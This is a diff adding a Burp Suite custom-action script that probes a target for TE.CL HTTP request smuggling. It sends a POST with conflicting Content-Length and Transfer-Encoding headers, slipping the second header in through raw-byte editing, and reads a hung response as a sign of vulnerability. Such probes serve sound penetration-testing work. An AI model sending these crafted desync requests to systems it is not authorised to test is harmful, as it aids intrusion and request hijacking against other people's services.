@@ -1,0 +1,44 @@
+// Custom Action: TE.CL Smuggling Check
+
+
+var body = "0\r\n\r\nX";
+
+// Build everything Burp's object model is fine with first
+var staged = requestResponse.request()
+    .withMethod("POST")
+    .withBody(body)
+    .withUpdatedHeader("Content-Length", "6");
+
+// Now force Transfer-Encoding into the literal bytes, after the object
+// has already settled its "clean" framing — this bypasses the header
+// setter's silent drop, because we're not asking the object to track
+// a Transfer-Encoding state, just handing Burp raw bytes to transmit.
+var rawText = staged.toString().replaceFirst(
+    "(?i)(Content-Length:\\s*6\\r\\n)",
+    "$1Transfer-Encoding: chunked\r\n"
+);
+
+var request = HttpRequest.httpRequest(staged.httpService(), ByteArray.byteArray(rawText));
+
+logging.logToOutput("Pre-send headers:\n" + request.toString());
+
+var options = RequestOptions.requestOptions()
+    .withHttpMode(HttpMode.HTTP_1)
+    .withResponseTimeout(10000);
+
+var sent = api.http().sendRequest(request, options);
+
+httpEditor.requestPane().set(sent.request().toByteArray());
+if (sent.response() != null) {
+    httpEditor.responsePane().set(sent.response().toByteArray());
+}
+
+if (sent.timingData().isPresent()) {
+    var timing = sent.timingData().get();
+    var ttfb = timing.timeBetweenRequestSentAndStartOfResponse();
+    var ttlb = timing.timeBetweenRequestSentAndEndOfResponse();
+    logging.logToOutput("[TE.CL] TTFB: " + (ttfb != null ? ttfb.toMillis() + " ms" : "n/a")
+        + " | TTLB: " + (ttlb != null ? ttlb.toMillis() + " ms" : "n/a"));
+} else {
+    logging.logToOutput("[TE.CL] No response / connection likely hung (possible vuln signal).");
+}
